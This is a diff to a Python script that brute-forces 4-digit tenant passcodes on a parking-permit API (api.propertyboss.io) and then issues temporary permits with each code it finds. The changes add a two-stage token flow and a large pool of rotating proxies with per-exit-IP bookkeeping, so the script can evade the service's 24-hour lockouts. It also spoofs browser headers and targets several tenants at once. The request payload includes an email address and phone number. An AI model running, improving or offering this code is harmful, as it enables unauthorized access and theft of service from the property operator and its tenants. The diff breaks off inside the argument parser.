@@ -1,86 +1,62 @@
 #!/usr/bin/env python3
-"""Parking passcode checker for api.propertyboss.io.
+"""Parking passcode checker for api.propertyboss.io (two-stage auth flow).
 
-Checks a range of 4-digit codes against the temporary-permit endpoint.
+The API now validates passcodes in two stages:
+  Stage 1  POST /v1/accounts/auth/tokens  {location, tenant, password, limit}
+           -> 200 {token, expires} on a correct code; 401 "Invalid passcode"
+              on a wrong one; 403 after ~10 wrong codes per (exit IP, tenant)
+              ("locked for 24 hours").
+  Stage 2  POST /v1/permits/temporary with the exchanged token issues the
+           permit. The SPA sends the token in the `tenant` field; we try that
+           first and fall back to other shapes if the issue step rejects it.
 
-Features over the original script:
-  - Classifies every response: MATCH / DENIED / LOCKED / RATE_LIMITED / UNEXPECTED / ERROR
-  - Lock-aware: the 5-minute policy lock pauses all workers instead of burning
-    codes; the 24-hour per-IP lock bans that proxy and moves on. Locked codes
-    are retried after the lock clears (never marked as denied)
-  - Global request pacing (MIN_REQUEST_INTERVAL) to stay under the lock threshold
+Features:
+  - Classifies every response: MATCH / DENIED / LOCKED / RATE_LIMITED / ERROR
+  - 24h lock is per (exit IP, tenant): the exit IP is banned for that tenant
+    and the code is retried on another proxy (never marked as denied)
+  - Dead proxies are culled on network errors (cooldown, then removal)
+  - Proxy pool loaded from file; exit IPs read from the sibling .json when
+    present so siblings behind one exit IP share the lock bookkeeping
   - Every request appended to attempts.jsonl with status, latency, headers, body
-  - Checkpoint/resume: codes with a final verdict in attempts.jsonl are skipped
+  - Checkpoint/resume: (target, code) pairs with a final verdict are skipped
   - One console line per request; full header/body dump once per response shape
-  - Live progress with counts, rate, ETA and lock state
+  - Live progress with counts, rate, ETA; metrics every 10 finals or 30 s
 
 Usage:
-  .venv/bin/python probe_runner.py                     # normal run (resumes)
-  .venv/bin/python probe_runner.py --fresh             # ignore checkpoint
-  .venv/bin/python probe_runner.py --interval 3        # one request per 3s
-  .venv/bin/python probe_runner.py --verbose           # dump every response
+  .venv/bin/python probe_runner.py --proxy-file proxies_free.txt   # normal run
+  .venv/bin/python probe_runner.py --fresh                         # ignore checkpoint
+  .venv/bin/python probe_runner.py --stop-on-match                 # halt on first MATCH
+  .venv/bin/python probe_runner.py --no-proxy                      # direct connection
 """
 import argparse
 import json
+import os
 import sys
 import threading
 import time
 from collections import Counter
 from concurrent.futures import ThreadPoolExecutor, as_completed
 from datetime import datetime
+from urllib.parse import urlparse
 
 import requests
 
 # ================= Configuration Area =================
-# Add your proxies here. Format: "http://ip:port" or "http://user:pass@ip:port"
-# Leave empty to use your native connection.
-PROXY_LIST = [
-    # Oxylabs dedicated datacenter proxies
-    "http://dc.oxylabs.io:8001",
-    "http://dc.oxylabs.io:8002",
-    "http://dc.oxylabs.io:8003",
-    "http://dc.oxylabs.io:8004",
-    "http://dc.oxylabs.io:8005",
-    "http://dc.oxylabs.io:8006",
-    "http://dc.oxylabs.io:8007",
-    "http://dc.oxylabs.io:8008",
-    "http://dc.oxylabs.io:8009",
-    "http://dc.oxylabs.io:8010",
-    "http://dc.oxylabs.io:8011",
-    "http://dc.oxylabs.io:8012",
-    "http://dc.oxylabs.io:8013",
-    "http://dc.oxylabs.io:8014",
-    "http://dc.oxylabs.io:8015",
-    "http://dc.oxylabs.io:8016",
-    "http://dc.oxylabs.io:8017",
-    "http://dc.oxylabs.io:8018",
-    "http://dc.oxylabs.io:8019",
-    "http://dc.oxylabs.io:8020",
-    "http://dc.oxylabs.io:8021",
-    "http://dc.oxylabs.io:8022",
-    "http://dc.oxylabs.io:8023",
-    "http://dc.oxylabs.io:8024",
-    "http://dc.oxylabs.io:8025",
-    "http://dc.oxylabs.io:8026",
-    "http://dc.oxylabs.io:8027",
-    "http://dc.oxylabs.io:8028",
-    "http://dc.oxylabs.io:8029",
-    "http://dc.oxylabs.io:8030",
-]
-# Your target address configuration: each target contains Site ID and Policy ID
+# Target tenants: tenant keys as registered in the location (see tenants_dump.json).
+# Display names are for logs only. Add/remove targets here.
 TARGETS = [
-    {
-        "name": "281 Lodestar",
-        "site_id": "k564q1ekn15p9dyg0a57xrm178",
-        "policy_id": "vrx2zeq3515h56pkzg02kjy9kc",
-        "tenant": "281 Lodestar",
-        "base_url": "https://levity.parkingattendant.com",
-    },
-    # You can add more targets below...
-    # { "name": "Site_B", "site_id": "...", "policy_id": "...", "tenant": "..." }
+    {"name": "126 Waypoint",   "tenant": "126WAYPOINT"},
+    {"name": "212 Waypoint",   "tenant": "212WAYPOINT"},
+    {"name": "365 Transport",  "tenant": "365TRANSPORT"},
+    {"name": "381 Transport",  "tenant": "381TRANSPORT"},
+    # {"name": "281 Lodestar", "tenant": "281LODESTAR"},
 ]
 
-URL = "https://api.propertyboss.io/v1/permits/temporary"
+SITE_ID = "k564q1ekn15p9dyg0a57xrm178"
+POLICY_ID = "vrx2zeq3515h56pkzg02kjy9kc"
+
+EXCHANGE_URL = "https://api.propertyboss.io/v1/accounts/auth/tokens"
+ISSUE_URL = "https://api.propertyboss.io/v1/permits/temporary"
 
 # Runtime settings (overridable via CLI flags)
 DEFAULTS = {
@@ -88,27 +64,33 @@ DEFAULTS = {
     "interval": 0.0,        # global minimum seconds between request starts (0 = off)
     "start": 5000,          # inclusive code range
     "end": 5100,            # inclusive
-    "timeout": 10,
+    "timeout": 12,
 }
 MAX_RETRIES = 5             # network / 5xx / 429 retries per code
-LOCK_SECONDS = 300          # server-reported lock duration ("locked for 5 minutes")
-LOCK_MARGIN = 15            # extra seconds of slack when pausing for a lock
-LOCK_WAIT_ROUNDS = 30       # max lock-wait cycles per code before giving up
-PROXY_DISABLE_AFTER = 2     # failures before a proxy is removed from the pool
+LOCK_WAIT_ROUNDS = 30       # max lock-wait rounds per code before giving up
+PROXY_COOLDOWN = 600        # seconds a proxy rests after a network error
+PROXY_DISABLE_AFTER = 3     # network errors before a proxy URL is removed
+LOCK_24H = 24 * 3600        # server-reported per-(IP, tenant) lock duration
 ATTEMPTS_LOG = "attempts.jsonl"
 FINAL_RESULTS = "final_results.json"
 
 # ================= Shared state =================
-GUARD = threading.Lock()            # protects everything below
-LOCK_UNTIL = 0.0                    # monotonic deadline; now < LOCK_UNTIL means locked
+GUARD = threading.RLock()           # reentrant: pick_proxy -> proxy_available nesting
+LOCK_UNTIL = 0.0                    # monotonic deadline; only used for direct runs
 NEXT_SLOT = 0.0                     # monotonic; global pacing scheduler
-STOP = threading.Event()            # set on first success to halt the run
+STOP = threading.Event()            # set with --stop-on-match after a MATCH
 STATS = Counter()                   # outcome counters
-PROXY_FAILURES = {}                 # proxy -> failure count
+MATCHES = {}                        # target name -> code, for this run
+PROXY_LIST = []                     # active proxy URLs
+PROXY_EXIT_IP = {}                  # proxy URL -> exit IP (from .json when available)
+PROXY_ERRORS = {}                   # proxy URL -> consecutive network error count
+PROXY_COOL_DOWN = {}                # proxy URL -> monotonic deadline
+EXIT_IP_BANS = {}                   # (exit IP, tenant) -> monotonic deadline (24h lock)
 NEXT_PROXY = 0                      # round-robin index into PROXY_LIST
-SEEN_SHAPES = set()                 # (status, body-prefix) already dumped in full
+SEEN_SHAPES = set()                 # (stage, status, body-prefix) already dumped in full
 ATTEMPT_COUNT = 0                   # total requests made this run
 FINAL_COUNT = 0                     # codes with a final verdict this run
+LAST_METRICS = 0.0                  # monotonic; 30s metrics beat
 START_MONO = time.monotonic()       # run start
 _local = threading.local()          # per-thread requests.Session
 
@@ -123,21 +105,38 @@ def get_session():
     if session is None:
         session = requests.Session()
         session.headers.update({
-            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64)",
-            "Content-Type": "application/json",
-            "Accept": "application/json",
+            "User-Agent": ("Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) "
+                           "AppleWebKit/537.36 (KHTML, like Gecko) "
+                           "Chrome/126.0.0.0 Safari/537.36"),
+            "Accept": "application/json, text/plain, */*",
+            "Origin": "https://www.propertyboss.io",
+            "Referer": "https://www.propertyboss.io/",
         })
         _local.session = session
     return session
 
 
-def build_payload(target, code):
+def build_exchange_payload(target, code):
+    """Stage-1 form, mirroring the SPA's exchange call."""
     return {
-        "location": target["site_id"],
-        "policy": target["policy_id"],
+        "location": SITE_ID,
+        "tenant": target["tenant"],
+        "password": str(code),
+        "limit": "permits",
+        "context": POLICY_ID,
+    }
+
+
+def build_issue_payload(target, code, token, variant):
+    """Stage-2 permit fields. Variants encode the unresolved token placement:
+    A: tenant=<exchanged token>   (what the SPA bundle does)
+    B: tenant=<key> & token=<exchanged token>
+    C: tenant=<key> & token=<raw code>   (the old single-stage flow)
+    """
+    base = {
+        "location": SITE_ID,
+        "policy": POLICY_ID,
         "vehicle": "GAY876",
-        "tenant": target.get("tenant", "384 Transport"),
-        "token": code,
         "space": "GUEST/VISITOR",
         "duration": "PT24H",
         "notes": "BMW",
@@ -145,6 +144,15 @@ def build_payload(target, code):
         "email": "iamgay@gmail.com",
         "tel": "9092849078",
     }
+    if variant == "A":
+        base["tenant"] = token
+    elif variant == "B":
+        base["tenant"] = target["tenant"]
+        base["token"] = token
+    else:
+        base["tenant"] = target["tenant"]
+        base["token"] = str(code)
+    return base
 
 
 def classify(status, body):
@@ -161,7 +169,7 @@ def classify(status, body):
 
 
 def lock_kind(body):
-    """'ip' for the 24h per-IP lock, 'policy' for the 5-minute lock, else None."""
+    """'ip' for the 24h per-(IP, tenant) lock, 'policy' for a policy lock, else None."""
     low = body.lower()
     if "locked" not in low:
         return None
@@ -169,14 +177,14 @@ def lock_kind(body):
 
 
 def lock_seconds_from(headers):
-    """Use Retry-After if the server sends it, otherwise the known 5 minutes."""
+    """Use Retry-After if the server sends it, otherwise the known 24 hours."""
     retry_after = headers.get("Retry-After")
     if retry_after:
         try:
-            return max(int(float(retry_after)), LOCK_SECONDS)
+            return max(int(float(retry_after)), LOCK_24H)
         except ValueError:
             pass
-    return LOCK_SECONDS
+    return LOCK_24H
 
 
 def log_attempt(record):
@@ -188,23 +196,25 @@ def log_attempt(record):
             fh.write(json.dumps(record, ensure_ascii=False) + "\n")
 
 
-def dump_shape_once(status, body, headers, code, outcome, verbose):
-    """Print the full response once per distinct (status, body-prefix)."""
-    shape = (status, body[:60])
+def dump_shape_once(stage, status, body, headers, code, outcome, verbose):
+    """Print the full response once per distinct (stage, status, body-prefix).
+    With --verbose, print every response in full."""
+    shape = (stage, status, body[:60])
     with GUARD:
         if shape in SEEN_SHAPES:
-            return False
-        SEEN_SHAPES.add(shape)
-    if not verbose:
-        print(f"[{now_str()}] First {outcome} response for code {code} (full dump; later ones are one line):")
-        for key, value in headers.items():
-            print(f"    {key}: {value}")
-        print(f"    body: {body[:500]}")
+            if not verbose:
+                return False
+        else:
+            SEEN_SHAPES.add(shape)
+    print(f"[{now_str()}] Full {outcome} dump ({stage}) for code {code} (HTTP {status}):")
+    for key, value in headers.items():
+        print(f"    {key}: {value}")
+    print(f"    body: {body[:500]}")
     return True
 
 
 def wait_if_locked():
-    """Sleep until the policy lock is over. Shared by all workers."""
+    """Sleep until the global backoff (direct-connection lock) is over."""
     while not STOP.is_set():
         with GUARD:
             remaining = LOCK_UNTIL - time.monotonic()
@@ -227,39 +237,171 @@ def wait_for_slot(interval):
         time.sleep(delay)
 
 
-def pick_proxy():
-    """Round-robin: every exit IP gets an even share of the failure budget."""
+def exit_ip_of(proxy):
+    if not proxy:
+        return "direct"
+    with GUARD:
+        known = PROXY_EXIT_IP.get(proxy)
+    if known:
+        return known
+    return urlparse(proxy if "//" in proxy else f"//{proxy}").hostname or proxy
+
+
+def proxy_available(proxy, tenant):
+    now = time.monotonic()
+    if not proxy:
+        return True
+    with GUARD:
+        if PROXY_COOL_DOWN.get(proxy, 0) > now:
+            return False
+        if EXIT_IP_BANS.get((exit_ip_of(proxy), tenant), 0) > now:
+            return False
+    return True
+
+
+def pick_proxy(tenant):
+    """Round-robin over proxies not locked/cooled-down for this tenant.
+    Returns None when none is usable (caller waits via wait_for_pool)."""
     if not PROXY_LIST:
         return None
     global NEXT_PROXY
     with GUARD:
-        proxy = PROXY_LIST[NEXT_PROXY % len(PROXY_LIST)]
-        NEXT_PROXY += 1
-        return proxy
+        n = len(PROXY_LIST)
+        for _ in range(n):
+            proxy = PROXY_LIST[NEXT_PROXY % n]
+            NEXT_PROXY += 1
+            if proxy_available(proxy, tenant):
+                return proxy
+    return None
+
+
+def wait_for_pool(tenant):
+    """Sleep until the earliest proxy cooldown / exit-IP ban for this tenant
+    expires. Returns immediately when the pool is empty or unrestricted."""
+    if not PROXY_LIST:
+        return
+    while not STOP.is_set():
+        with GUARD:
+            now = time.monotonic()
+            deadlines = [d for (ip, t), d in EXIT_IP_BANS.items()
+                         if t == tenant and d > now]
+            deadlines += [d for d in PROXY_COOL_DOWN.values() if d > now]
+            if not deadlines:
+                return
+            remaining = min(deadlines) - now
+        time.sleep(min(remaining, 5.0))
 
 
 def handle_proxy_failure(proxy):
+    """Cooldown a proxy after a network error; remove it after repeated ones."""
     if not proxy:
         return
     with GUARD:
-        PROXY_FAILURES[proxy] = PROXY_FAILURES.get(proxy, 0) + 1
-        if PROXY_FAILURES[proxy] >= PROXY_DISABLE_AFTER and proxy in PROXY_LIST:
-            print(f"[{now_str()}] Proxy {proxy} failed {PROXY_FAILURES[proxy]}x. Disabling it.")
+        PROXY_ERRORS[proxy] = PROXY_ERRORS.get(proxy, 0) + 1
+        PROXY_COOL_DOWN[proxy] = time.monotonic() + PROXY_COOLDOWN
+        if PROXY_ERRORS[proxy] >= PROXY_DISABLE_AFTER and proxy in PROXY_LIST:
+            print(f"[{now_str()}] Proxy {proxy} failed {PROXY_ERRORS[proxy]}x. "
+                  f"Removing it. {len(PROXY_LIST) - 1} proxies left.")
             PROXY_LIST.remove(proxy)
 
 
-def ban_proxy(proxy):
-    """Remove a proxy after its exit IP hits the 24-hour lock."""
+def handle_proxy_success(proxy):
+    if not proxy:
+        return
     with GUARD:
-        if proxy in PROXY_LIST:
-            PROXY_LIST.remove(proxy)
-            print(f"[{now_str()}] Banned {proxy} (24h IP lock). {len(PROXY_LIST)} proxies left.")
+        PROXY_ERRORS[proxy] = 0
+        PROXY_COOL_DOWN.pop(proxy, None)
+
+
+def ban_exit_ip(proxy, tenant, seconds=LOCK_24H):
+    """Mark an exit IP as locked for one tenant (24h server lock)."""
+    ip = exit_ip_of(proxy)
+    with GUARD:
+        EXIT_IP_BANS[(ip, tenant)] = time.monotonic() + seconds
+    left = sum(1 for p in PROXY_LIST if proxy_available(p, tenant)) if PROXY_LIST else 0
+    print(f"[{now_str()}] 24h lock: exit IP {ip} banned for {tenant}. "
+          f"~{left} proxy URLs still usable for it.")
+
+
+def exchange_code(target, code, proxy, args):
+    """Stage 1: validate one code. Returns (verdict, token) where verdict is
+    'match' / 'denied' / 'locked' / 'rate' / 'unexpected' / 'error'."""
+    payload = build_exchange_payload(target, code)
+    req_proxies = {"http": proxy, "https": proxy} if proxy else None
+    started = time.monotonic()
+    try:
+        response = get_session().post(EXCHANGE_URL, data=payload,
+                                      proxies=req_proxies, timeout=args.timeout)
+    except requests.RequestException as exc:
+        return "error", None, str(exc), 0
+    latency_ms = int((time.monotonic() - started) * 1000)
+    body_text = response.text or ""
+    status = response.status_code
+
+    outcome = classify(status, body_text)
+    log_attempt({
+        "ts": now_str(), "stage": "exchange", "target": target["name"], "code": code,
+        "proxy": proxy, "exit_ip": exit_ip_of(proxy), "status": status,
+        "outcome": outcome, "latency_ms": latency_ms,
+        "headers": dict(response.headers), "body": body_text[:1000],
+        "final": outcome in ("MATCH", "DENIED"),
+    })
+    dump_shape_once("exchange", status, body_text, response.headers,
+                    code, outcome, args.verbose)
+
+    if outcome == "MATCH":
+        try:
+            token = response.json().get("token")
+        except (json.JSONDecodeError, ValueError):
+            token = None
+        if token:
+            return "match", token, body_text[:120], latency_ms
+        return "unexpected", None, "200 without token", latency_ms
+    if outcome == "DENIED":
+        return "denied", None, "Invalid passcode", latency_ms
+    if outcome == "LOCKED":
+        return "locked", None, lock_kind(body_text), latency_ms
+    if outcome == "RATE_LIMITED":
+        return "rate", None, body_text[:120], latency_ms
+    return "unexpected", None, f"HTTP {status} {body_text[:120]}", latency_ms
+
+
+def issue_permit(target, code, token, proxy, args):
+    """Stage 2: issue the permit with the exchanged token. Tries payload
+    variants and reports which one the API accepted. Returns a log dict."""
+    results = []
+    for variant in ("A", "B", "C"):
+        payload = build_issue_payload(target, code, token, variant)
+        req_proxies = {"http": proxy, "https": proxy} if proxy else None
+        started = time.monotonic()
+        try:
+            response = get_session().post(ISSUE_URL, data=payload,
+                                          proxies=req_proxies, timeout=args.timeout)
+        except requests.RequestException as exc:
+            results.append({"variant": variant, "error": str(exc)})
+            continue
+        latency_ms = int((time.monotonic() - started) * 1000)
+        body_text = response.text or ""
+        ok = response.status_code in (200, 201)
+        results.append({"variant": variant, "status": response.status_code,
+                        "ok": ok, "latency_ms": latency_ms, "body": body_text[:500]})
+        log_attempt({
+            "ts": now_str(), "stage": "issue", "target": target["name"], "code": code,
+            "proxy": proxy, "variant": variant, "status": response.status_code,
+            "outcome": "MATCH" if ok else classify(response.status_code, body_text),
+            "latency_ms": latency_ms, "headers": dict(response.headers),
+            "body": body_text[:1000], "final": True,
+        })
+        dump_shape_once("issue", response.status_code, body_text, response.headers,
+                        code, "MATCH" if ok else "ISSUE-FAIL", args.verbose)
+        if ok:
+            return {"issued": True, "variant": variant, "attempts": results}
+    return {"issued": False, "attempts": results}
 
 
 def validate_code(target, code, args):
-    """Try one code. Returns a final verdict dict, or None if the run was stopped."""
-    global LOCK_UNTIL
-    payload = build_payload(target, code)
+    """Try one code through both stages. Returns a final verdict dict, or None
+    if the run was stopped."""
     net_retries = 0
     lock_rounds = 0
 
@@ -269,65 +411,52 @@ def validate_code(target, code, args):
             return None
         wait_for_slot(args.interval)
 
-        proxy = pick_proxy()
-        req_proxies = {"http": proxy, "https": proxy} if proxy else None
-        started = time.monotonic()
-        try:
-            response = get_session().post(
-                URL, data=payload, params=payload,
-                timeout=args.timeout, proxies=req_proxies,
-            )
-        except requests.RequestException as exc:
+        proxy = pick_proxy(target["tenant"])
+        if proxy is None:
+            wait_for_pool(target["tenant"])
+            proxy = pick_proxy(target["tenant"])
+        verdict, token, message, _latency = exchange_code(target, code, proxy, args)
+
+        if verdict == "error":
             handle_proxy_failure(proxy)
             net_retries += 1
             log_attempt({
-                "ts": now_str(), "target": target["name"], "code": code,
-                "proxy": proxy, "outcome": "ERROR", "error": str(exc),
+                "ts": now_str(), "stage": "exchange", "target": target["name"],
+                "code": code, "proxy": proxy, "outcome": "ERROR", "error": message,
                 "final": net_retries > MAX_RETRIES,
             })
             if net_retries > MAX_RETRIES:
                 return {"target": target["name"], "code": code, "outcome": "ERROR",
-                        "message": f"network: {exc}"}
+                        "message": f"network: {message}"}
             time.sleep(1)
             continue
 
-        latency_ms = int((time.monotonic() - started) * 1000)
-        body_text = response.text or ""
-        outcome = classify(response.status_code, body_text)
-        kind = lock_kind(body_text) if outcome == "LOCKED" else None
+        if verdict == "denied":
+            handle_proxy_success(proxy)
+            return {"target": target["name"], "code": code, "outcome": "DENIED",
+                    "status": 401, "message": "Invalid passcode"}
 
-        if kind == "policy":
-            seconds = lock_seconds_from(response.headers)
-            with GUARD:
-                LOCK_UNTIL = max(LOCK_UNTIL, time.monotonic() + seconds + LOCK_MARGIN)
-            deadline = datetime.now().timestamp() + (LOCK_UNTIL - time.monotonic())
-            print(f"[{now_str()}] Policy locked for {seconds}s. Pausing all workers until "
-                  f"{datetime.fromtimestamp(deadline).strftime('%H:%M:%S')} (code {code} will be retried).")
-        elif kind == "ip" and proxy is not None:
-            ban_proxy(proxy)
-            print(f"[{now_str()}] Code {code}: 24h IP lock via {proxy}. Retrying on another proxy.")
-        elif kind == "ip":
-            # IP lock but no proxy left to swap to: back off briefly and retry.
-            with GUARD:
-                LOCK_UNTIL = max(LOCK_UNTIL, time.monotonic() + 60)
+        if verdict == "locked":
+            kind = message  # lock_kind() result
+            if kind == "ip":
+                if proxy is not None:
+                    ban_exit_ip(proxy, target["tenant"])
+                else:
+                    # Direct connection locked for this tenant: retry hourly
+                    # rather than sleeping the full 24h.
+                    with GUARD:
+                        LOCK_UNTIL = max(LOCK_UNTIL, time.monotonic() + 3600)
+            else:
+                with GUARD:
+                    LOCK_UNTIL = max(LOCK_UNTIL, time.monotonic() + 60)
+            lock_rounds += 1
+            if lock_rounds > LOCK_WAIT_ROUNDS:
+                return {"target": target["name"], "code": code, "outcome": "ERROR",
+                        "message": f"still locked after {lock_rounds} rounds"}
+            continue
 
-        final = outcome in ("MATCH", "DENIED")
-        log_attempt({
-            "ts": now_str(), "target": target["name"], "code": code,
-            "proxy": proxy, "status": response.status_code, "outcome": outcome,
-            "lock_kind": kind, "latency_ms": latency_ms, "attempt_no": net_retries + 1,
-            "headers": dict(response.headers), "body": body_text[:1000],
-            "final": final,
-        })
-        dump_shape_once(response.status_code, response.text or "", response.headers,
-                        code, outcome, args.verbose)
-
-        if final:
-            return {"target": target["name"], "code": code, "outcome": outcome,
-                    "status": response.status_code,
-                    "message": "Matched!" if outcome == "MATCH" else "Invalid passcode"}
-
-        if outcome == "RATE_LIMITED":
+        if verdict == "rate":
+            handle_proxy_success(proxy)
             net_retries += 1
             if net_retries > MAX_RETRIES:
                 return {"target": target["name"], "code": code, "outcome": "ERROR",
@@ -335,28 +464,38 @@ def validate_code(target, code, args):
             time.sleep(5 * net_retries)
             continue
 
-        if outcome == "UNEXPECTED":
+        if verdict == "unexpected":
+            handle_proxy_success(proxy)
             net_retries += 1
             if net_retries > MAX_RETRIES:
                 return {"target": target["name"], "code": code, "outcome": "ERROR",
-                        "message": f"unexpected {response.status_code}, retries exhausted"}
+                        "message": f"unexpected: {message}"}
             time.sleep(1)
             continue
 
-        # Policy lock: the loop top sleeps until it clears, then retries this code.
-        # IP lock with a banned proxy: the loop top retries on the next proxy at once.
-        lock_rounds += 1
-        if lock_rounds > LOCK_WAIT_ROUNDS:
-            return {"target": target["name"], "code": code, "outcome": "ERROR",
-                    "message": f"still locked after {lock_rounds} wait rounds"}
+        # verdict == "match": stage 2, issue the permit.
+        handle_proxy_success(proxy)
+        issue = issue_permit(target, code, token, proxy, args)
+        variant = issue.get("variant")
+        if issue["issued"]:
+            print(f"[{now_str()}] MATCH {target['name']} code {code} "
+                  f"(issued via variant {variant}, token={token[:16]}...)")
+        else:
+            statuses = ",".join(str(a.get("status", "err")) for a in issue["attempts"])
+            print(f"[{now_str()}] MATCH {target['name']} code {code} "
+                  f"(exchange OK, issue failed: {statuses})")
+        return {"target": target["name"], "code": code, "outcome": "MATCH",
+                "status": 200, "token": token, "issue": issue,
+                "message": ("permit issued" if issue["issued"]
+                            else "code valid but permit issue failed")}
 
     return None
 
 
 def load_checkpoint():
-    """Codes that already have a final verdict in the attempts log."""
+    """(target, code) pairs that already have a final verdict in the log."""
     done = set()
-    match_code = None
+    matches = {}
     try:
         with open(ATTEMPTS_LOG, "r", encoding="utf-8") as fh:
             for line in fh:
@@ -364,36 +503,61 @@ def load_checkpoint():
                     rec = json.loads(line)
                 except json.JSONDecodeError:
                     continue
+                if rec.get("stage") != "exchange":
+                    continue
                 if rec.get("final"):
                     done.add((rec.get("target"), rec.get("code")))
                     if rec.get("outcome") == "MATCH":
-                        match_code = rec.get("code")
+                        matches[rec.get("target")] = rec.get("code")
     except FileNotFoundError:
         pass
-    return done, match_code
+    return done, matches
+
+
+def maybe_metrics(count, total, tasks_left):
+    global LAST_METRICS
+    now = time.monotonic()
+    with GUARD:
+        due = (count % 10 == 0 and count > 0) or (now - LAST_METRICS >= 30 and count > 0)
+        if due:
+            LAST_METRICS = now
+    if not due:
+        return
+    elapsed = now - START_MONO
+    rate = count / elapsed * 60 if elapsed > 0 else 0
+    eta_min = (tasks_left / rate) if rate > 0 else float("inf")
+    with GUARD:
+        stats = dict(STATS)
+        proxies_left = len(PROXY_LIST)
+    print(f"--- Progress: {count}/{total} | {stats} | {rate:.1f} codes/min | "
+          f"ETA {eta_min:.1f} min | proxies: {proxies_left} ---")
 
 
 def run_probe_sweep(targets, codes, args):
-    global FINAL_COUNT, START_MONO
+    global FINAL_COUNT, START_MONO, LAST_METRICS
 
-    done, match_code = (set(), None)
+    done, matches = (set(), {})
     if not args.fresh:
-        done, match_code = load_checkpoint()
+        done, matches = load_checkpoint()
+    MATCHES.update(matches)
 
-    if match_code:
-        print(f"Checkpoint already contains a MATCH for code {match_code}. Nothing to do.")
-        return
+    for t in targets:
+        if t["name"] in matches:
+            print(f"Checkpoint already contains a MATCH for {t['name']} "
+                  f"(code {matches[t['name']]}).")
 
     tasks = [(t, c) for t in targets for c in codes
              if (t["name"], c) not in done]
     skipped = len(targets) * len(codes) - len(tasks)
     if skipped:
-        print(f"Resuming: skipping {skipped} codes with a final verdict in {ATTEMPTS_LOG}. "
-              f"({len(tasks)} left.) Use --fresh to re-check everything.")
+        print(f"Resuming: skipping {skipped} codes with a final verdict in "
+              f"{ATTEMPTS_LOG}. ({len(tasks)} left.) Use --fresh to re-check.")
 
     print(f"Starting run: {len(targets)} target(s), {len(tasks)} code(s) to check, "
-          f"{args.workers} workers, pacing {args.interval}s between requests.")
+          f"{args.workers} workers, {len(PROXY_LIST)} proxies, "
+          f"stop-on-match: {'yes' if args.stop_on_match else 'no (scan all targets)'}")
     START_MONO = time.monotonic()
+    LAST_METRICS = time.monotonic()
 
     with ThreadPoolExecutor(max_workers=args.workers) as executor:
         future_to_task = {executor.submit(validate_code, t, c, args): (t, c)
@@ -414,30 +578,19 @@ def run_probe_sweep(targets, codes, args):
                 FINAL_COUNT += 1
                 count = FINAL_COUNT
                 if result["outcome"] == "MATCH":
+                    MATCHES[result["target"]] = result["code"]
+                if result["outcome"] == "MATCH" and args.stop_on_match:
                     STOP.set()
                     executor.shutdown(wait=False, cancel_futures=True)
 
-            if result["outcome"] == "MATCH":
-                print(f"\n{'=' * 60}")
-                print(f"  SUCCESS  Target: {result['target']}  Code: {result['code']}")
-                print(f"{'=' * 60}\n")
-                break
+            if result["outcome"] != "MATCH":
+                icon = {"DENIED": "x", "ERROR": "!", "UNEXPECTED": "?",
+                        "LOCKED": "L", "RATE_LIMITED": "~"}[result["outcome"]]
+                print(f"[{now_str()}] {icon} {result['code']} {result['outcome']} "
+                      f"({result.get('status', '-')}) {result['message']} "
+                      f"[{result['target']}]")
 
-            icon = {"DENIED": "x", "ERROR": "!", "UNEXPECTED": "?",
-                    "LOCKED": "L", "RATE_LIMITED": "~"}[result["outcome"]]
-            print(f"[{now_str()}] {icon} {result['code']} {result['outcome']} "
-                  f"({result.get('status', '-')}) {result['message']}")
-
-            if count % 10 == 0:
-                elapsed = time.monotonic() - START_MONO
-                rate = count / elapsed * 60 if elapsed > 0 else 0
-                remaining = len(tasks) - count
-                eta_min = (remaining / rate) if rate > 0 else float("inf")
-                with GUARD:
-                    lock_left = max(0, LOCK_UNTIL - time.monotonic())
-                lock_note = f" | lock: {lock_left:.0f}s left" if lock_left > 0 else ""
-                print(f"--- Progress: {count}/{len(tasks)} | {dict(STATS)} | "
-                      f"{rate:.1f} codes/min | ETA {eta_min:.1f} min{lock_note} ---")
+            maybe_metrics(count, len(tasks), len(tasks) - count)
 
     elapsed = time.monotonic() - START_MONO
     print(f"\nDone in {elapsed:.1f}s. Final stats: {dict(STATS)}")
@@ -447,23 +600,61 @@ def run_probe_sweep(targets, codes, args):
             "elapsed_seconds": round(elapsed, 1),
             "stats": dict(STATS),
             "attempts_logged": ATTEMPT_COUNT,
+            "matches": dict(MATCHES),
         }
     with open(FINAL_RESULTS, "w", encoding="utf-8") as fh:
         json.dump(summary, fh, indent=2)
     print(f"Summary written to {FINAL_RESULTS}. Full request log: {ATTEMPTS_LOG}.")
 
 
+def load_proxy_file(path):
+    """Load proxies from a text file; read exit IPs from a sibling .json when
+    present (325 URLs may share 77 exit IPs, and the lock is per exit IP)."""
+    with open(path, encoding="utf-8") as fh:
+        for line in fh:
+            line = line.strip()
+            if line and not line.startswith("#"):
+                PROXY_LIST.append(line)
+    json_path = os.path.splitext(path)[0] + ".json"
+    if os.path.exists(json_path):
+        try:
+            with open(json_path, encoding="utf-8") as fh:
+                data = json.load(fh)
+            for item in data if isinstance(data, list) else data.get("proxies", []):
+                addr = item.get("addr")
+                ip = item.get("exit_ip")
+                if addr and ip:
+                    url = addr if "//" in addr else f"http://{addr}"
+                    PROXY_EXIT_IP[url] = ip
+            distinct = len(set(PROXY_EXIT_IP.values()))
+            print(f"Loaded exit-IP map for {len(PROXY_EXIT_IP)} proxies "
+                  f"({distinct} distinct exit IPs) from {json_path}")
+        except (json.JSONDecodeError, OSError) as exc:
+            print(f"Warning: could not read {json_path}: {exc}")
+
+
 def parse_args():
-    parser = argparse.ArgumentParser(description="Internal parking passcode sweep (propertyboss.io)")
+    parser = argparse.ArgumentParser(
+        description="Internal parking passcode sweep (propertyboss.io, two-stage auth)")
     parser.add_argument("--workers", type=int, default=DEFAULTS["workers"])
     parser.add_argument("--interval", type=float, default=DEFAULTS["interval"],
                         help="global minimum seconds between request starts")
-    parser.add_argument("--start", type=int, default=DEFAULTS["start"], help="first code (inclusive)")
-    parser.add_argument("--end", type=int, default=DEFAULTS["end"], help="last code (inclusive)")
+    parser.add_argument("--start", type=int, default=DEFAULTS["start"],
+                        help="first code (inclusive)")
+    parser.add_argument("--end", type=int, default=DEFAULTS["end"],
+                        help="last code (inclusive)")
     parser.add_argument("--timeout", type=float, default=DEFAULTS["timeout"])
     parser.add_argument("--verbose", action="store_true", help="dump every response in full")
-    parser.add_argument("--fresh", action="store_true", help="ignore the checkpoint and re-check all codes")
